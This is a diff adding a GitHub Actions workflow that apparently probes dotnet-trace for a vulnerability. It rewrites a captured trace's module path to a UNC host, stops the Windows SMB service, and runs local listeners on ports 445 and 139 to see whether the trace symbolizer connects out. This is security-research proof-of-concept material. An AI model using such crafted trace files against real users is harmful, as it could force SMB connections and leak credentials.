@@ -1,0 +1,123 @@
+name: v4-h046 nested trace module path UNC probe
+
+on:
+  push:
+    branches: [v4-h046-trace-unc]
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: windows-latest
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Install served SDK/runtime levels
+        uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: |
+            10.0.405
+            11.0.101
+
+      - name: Toolchain
+        shell: pwsh
+        run: |
+          dotnet --list-sdks
+          dotnet --list-runtimes
+          [System.Runtime.InteropServices.RuntimeInformation]::OSDescription
+          $PSVersionTable.PSVersion
+          python --version
+          Get-Command python | Format-List Source
+
+      - name: Install served dotnet-trace 10.0.750501
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          New-Item -ItemType Directory -Force C:\v4h046\tools | Out-Null
+          dotnet tool install --tool-path C:\v4h046\tools dotnet-trace --version 10.0.750501
+          & C:\v4h046\tools\dotnet-trace.exe --version
+          Get-ChildItem -Recurse C:\v4h046\tools -Filter Microsoft.Diagnostics.Tracing.TraceEvent.dll | ForEach-Object {
+            "TRACEEVENT_DLL={0} bytes={1} sha256={2}" -f $_.FullName, $_.Length, (Get-FileHash $_.FullName -Algorithm SHA256).Hash
+          }
+          Copy-Item -Recurse -Force "$env:GITHUB_WORKSPACE\v4h046\*" C:\v4h046\
+
+      - name: Build target and module
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          New-Item -ItemType Directory -Force C:\v4h046\localpayload\payload | Out-Null
+          dotnet build C:\v4h046\evillib\evillib.csproj -c Release -v q --nologo
+          dotnet build C:\v4h046\target\target.csproj -c Release -v q --nologo
+          Copy-Item C:\v4h046\evillib\bin\Release\net11.0\H046EvilLib.dll C:\v4h046\localpayload\payload\H046EvilLib.dll
+          Copy-Item C:\v4h046\evillib\bin\Release\net11.0\H046EvilLib.pdb C:\v4h046\localpayload\payload\H046EvilLib.pdb
+          Get-ChildItem C:\v4h046\localpayload\payload | Format-Table Name,Length
+          (Get-FileHash C:\v4h046\localpayload\payload\H046EvilLib.dll -Algorithm SHA256).Hash
+
+      - name: Capture trace with a local module and patch its path to a UNC host
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $target = 'C:\v4h046\target\bin\Release\net11.0\h046target.dll'
+          $mod = 'C:\v4h046\localpayload\payload\H046EvilLib.dll'
+          $p = Start-Process -FilePath 'dotnet' -ArgumentList @($target, $mod) -PassThru -RedirectStandardOutput C:\v4h046\target.log -RedirectStandardError C:\v4h046\target.err
+          Start-Sleep -Seconds 2
+          & C:\v4h046\tools\dotnet-trace.exe collect --process-id $p.Id --duration 00:00:03 --profile dotnet-sampled-thread-time --rundown --output C:\v4h046\trace-local.nettrace
+          Start-Sleep -Seconds 1
+          try { Stop-Process -Id $p.Id -Force } catch {}
+          Write-Host '=== target.log ==='
+          Get-Content C:\v4h046\target.log
+          Write-Host '=== target.err ==='
+          Get-Content C:\v4h046\target.err -ErrorAction SilentlyContinue
+          Write-Host '=== patch trace module path to same-length UNC path ==='
+          python C:\v4h046\patch_trace.py C:\v4h046\trace-local.nettrace $mod C:\v4h046\trace-unc.nettrace
+          Get-ChildItem C:\v4h046\trace-*.nettrace | Format-Table Name,Length
+          Get-FileHash C:\v4h046\trace-local.nettrace,C:\v4h046\trace-unc.nettrace -Algorithm SHA256 | Format-Table Hash,Path
+
+      - name: Probe served symbolizer with loopback listeners on SMB ports
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          Write-Host ("PHASE_STOP_SERVER utc=" + (Get-Date).ToUniversalTime().ToString('o'))
+          Stop-Service LanmanServer -Force -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 2
+          Remove-Item C:\v4h046\listener-445.log,C:\v4h046\listener-139.log -ErrorAction SilentlyContinue
+          $l445 = Start-Process -FilePath 'python' -ArgumentList @('C:\v4h046\listener.py','445','C:\v4h046\listener-445.log','420') -PassThru -WindowStyle Hidden
+          $l139 = Start-Process -FilePath 'python' -ArgumentList @('C:\v4h046\listener.py','139','C:\v4h046\listener-139.log','420') -PassThru -WindowStyle Hidden
+          Start-Sleep -Seconds 2
+          Write-Host ("PHASE_HOSTILE_REPORT utc=" + (Get-Date).ToUniversalTime().ToString('o'))
+          $rp = Start-Process -FilePath 'C:\v4h046\tools\dotnet-trace.exe' -ArgumentList @('report','C:\v4h046\trace-unc.nettrace','topN','-n','6') -PassThru -RedirectStandardOutput C:\v4h046\report-unc.txt -RedirectStandardError C:\v4h046\report-unc.err
+          if (-not $rp.WaitForExit(180000)) { Write-Host 'REPORT_UNC_TIMEOUT_180S'; try { $rp.Kill() } catch {} }
+          Get-Content C:\v4h046\report-unc.txt -ErrorAction SilentlyContinue
+          Get-Content C:\v4h046\report-unc.err -ErrorAction SilentlyContinue
+          Write-Host ("PHASE_HOSTILE_CONVERT utc=" + (Get-Date).ToUniversalTime().ToString('o'))
+          $cp = Start-Process -FilePath 'C:\v4h046\tools\dotnet-trace.exe' -ArgumentList @('convert','C:\v4h046\trace-unc.nettrace','--format','Speedscope','-o','C:\v4h046\out-unc.json') -PassThru -RedirectStandardOutput C:\v4h046\convert-unc.txt -RedirectStandardError C:\v4h046\convert-unc.err
+          if (-not $cp.WaitForExit(180000)) { Write-Host 'CONVERT_UNC_TIMEOUT_180S'; try { $cp.Kill() } catch {} }
+          Get-Content C:\v4h046\convert-unc.txt -ErrorAction SilentlyContinue
+          Get-Content C:\v4h046\convert-unc.err -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 2
+          Write-Host ("PHASE_BENIGN_LOCAL utc=" + (Get-Date).ToUniversalTime().ToString('o'))
+          & C:\v4h046\tools\dotnet-trace.exe report C:\v4h046\trace-local.nettrace topN -n 6 2>&1 | Tee-Object C:\v4h046\report-local.txt
+          & C:\v4h046\tools\dotnet-trace.exe convert C:\v4h046\trace-local.nettrace --format Speedscope -o C:\v4h046\out-local.json 2>&1 | Tee-Object C:\v4h046\convert-local.txt
+          Start-Sleep -Seconds 2
+          Write-Host ("PHASE_LISTENER_LOGS utc=" + (Get-Date).ToUniversalTime().ToString('o'))
+          if (Test-Path C:\v4h046\listener-445.log) { Get-Content C:\v4h046\listener-445.log } else { Write-Host 'NO_445_LOG' }
+          if (Test-Path C:\v4h046\listener-139.log) { Get-Content C:\v4h046\listener-139.log } else { Write-Host 'NO_139_LOG' }
+          try { Stop-Process -Id $l445.Id -Force } catch {}
+          try { Stop-Process -Id $l139.Id -Force } catch {}
+
+      - name: Upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: v4-h046-trace-unc-evidence
+          path: |
+            C:\v4h046\*.log
+            C:\v4h046\*.txt
+            C:\v4h046\*.err
+            C:\v4h046\*.nettrace
+          if-no-files-found: warn
